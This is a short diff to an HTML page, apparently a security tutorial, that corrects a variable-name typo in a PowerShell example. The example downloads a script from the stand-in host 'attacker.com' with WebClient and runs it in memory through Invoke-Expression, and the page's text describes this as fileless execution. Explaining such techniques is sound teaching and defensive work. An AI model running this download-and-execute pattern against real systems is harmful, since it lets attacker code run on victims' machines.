@@ -420,7 +420,7 @@ Invoke-Expression $response.Content</code></pre>
         <pre><code>$downloader = New-Object System.Net.WebClient
 $payload    = "https://attacker.com/anyscript.ps1"
 $command    = $downloader.DownloadString($payload)
-Invoke-Expression $comando</code></pre>
+Invoke-Expression $command</code></pre>
 
         <p>This downloads and executes <code>script.ps1</code> directly in memory.</p>
 
